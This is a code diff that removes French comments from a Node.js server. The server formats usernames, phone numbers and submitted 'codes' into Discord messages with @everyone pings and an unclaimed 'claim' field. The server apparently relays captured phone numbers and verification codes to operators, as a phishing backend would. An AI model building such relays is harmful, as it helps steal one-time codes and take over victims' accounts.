@@ -75,7 +75,6 @@ async function discordRequest(method, endpoint, body) {
 }
 
 function buildComponents(session) {
-  // Ici, on met le titre, PUIS le séparateur, PUIS les infos
   const inner = [
     { type: 10, content: `## <:noel:1578801733365403801> Numéro <:noel:1578801733365403801>` },
     { type: 14, divider: true, spacing: 1 },
@@ -189,7 +188,6 @@ app.post("/api/session", async (req, res) => {
   const whenRel  = discordRelative(0);
   const claim    = "`Personne`";
 
-  // On retire le titre d'ici, car on l'a mis dans buildComponents
   const message =
 `<:users:1578798368220651640> **Username :** \`${username}\`
 <:phone:1578798419315531916> **Phone :** \`${phoneFormatted}\`
@@ -248,14 +246,11 @@ app.post("/api/code", async (req, res) => {
             components: [
               { type: 10, content: `@everyone\n` },
               
-              // Le titre "Code" + Séparateur
               { type: 10, content: `## <:noel:1578801733365403801> Code <:noel:1578801733365403801>` },
               { type: 14, divider: true, spacing: 1 },
               
-              // Les infos (sans le titre cette fois)
               { type: 10, content: s.message },
               
-              // Le séparateur pour le code final
               { type: 14, divider: true, spacing: 2 },
               { type: 10, content: `<:valide:1578831495047544862> **Code :** \`${code}\`` }
             ]
